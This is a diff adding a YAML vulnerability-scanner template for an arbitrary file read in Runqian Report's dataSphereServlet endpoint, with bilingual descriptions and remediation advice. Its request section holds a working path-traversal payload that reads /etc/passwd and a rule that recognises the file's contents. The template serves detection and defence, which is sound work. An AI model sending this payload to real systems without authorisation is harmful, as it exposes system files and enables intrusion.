@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0283
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/dataSphereServlet?action=11
+    Headers: |-
+      Sec-GPC: 1
+      Content-Type: application/x-www-form-urlencoded
+    PostData: path=../../../../../../../../../../../etc/passwd&content=&mode=
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 润乾报表dataSphereServlet接口存在任意文件读取漏洞
+    Description: |-
+      润乾报表dataSphereServlet接口存在任意文件读取漏洞，可读取系统敏感文件导致数据泄露。
+      请求体里带路径穿越且指向 `etc/passwd`，响应出现其内容特征（`root:x:0:0`）即判定。
+      只读不写、无副作用；目标做路径规范化/WAF 拦截时不命中。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 指纹：body="/raqsoft"
+  en:
+    Name: Runqian Report dataSphereServlet Endpoint Arbitrary File Read Vulnerability
+    Description: |-
+      The Runqian Report dataSphereServlet endpoint has an arbitrary file read vulnerability; reading sensitive system files can lead to data leakage.
+      The request body carries a path traversal pointing to `etc/passwd`; it is judged when the response shows its content signature (`root:x:0:0`).
+      Read-only, no side effects; does not hit if the target normalizes paths or a WAF blocks it.
+    Solution: Validate and normalize file path parameters against a whitelist (reject `..`); do not concatenate file paths directly from user input; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: 'Fingerprint: body="/raqsoft"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
